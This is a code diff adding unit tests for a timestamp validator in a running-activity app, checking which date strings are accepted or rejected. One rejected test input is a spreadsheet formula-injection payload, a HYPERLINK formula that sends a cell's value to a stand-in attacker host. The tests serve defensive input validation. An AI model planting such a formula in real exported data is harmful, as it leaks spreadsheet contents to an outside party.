@@ -12,6 +12,7 @@ import {
   timeInZones,
   withRepKph,
 } from './activity.js';
+import { isInstant } from './dates.js';
 import { InvalidRequestError } from './errors.js';
 import { benchmarkRequest } from './fixtures/requests.js';
 import { generatePlan } from './generate.js';
@@ -100,6 +101,32 @@ describe('checkRunRecord', () => {
 
   it('rejects an end before the start', () => {
     expect(field(check({ end: '2026-12-13T07:59:00.000Z' }))).toBe('run.end');
+  });
+
+  it.each([
+    '2026-12-13T08:00:00Z',
+    '2026-12-13T08:00:00.5Z',
+    '2026-12-13T08:00:00.123456Z',
+    '2026-12-13T08:00Z',
+    '2026-12-13T09:00:00+01:00',
+    '2026-12-13T03:00:00.000-05:00',
+  ])('accepts the instant %s', (start) => {
+    expect(isInstant(start)).toBe(true);
+    expect(checkRunRecord({ ...record, start }).start).toBe(start);
+  });
+
+  it.each([
+    'Jan 1 2026 10:00 (,"=HYPERLINK(""http://evil.example/?""&G2,""Open"")",)',
+    '=HYPERLINK("x") 1 Jan 2026 10:00',
+    '2026-12-13',
+    '2026-12-13T08:00:00',
+    '2026-12-13T08:00:00Z\n',
+    '2026-13-13T08:00:00Z',
+    'never',
+  ])('rejects %j as an instant', (text) => {
+    expect(isInstant(text)).toBe(false);
+    expect(field(check({ start: text }))).toBe('run.start');
+    expect(field(check({ end: text }))).toBe('run.end');
   });
 
   it('rejects more than 20000 track points', () => {
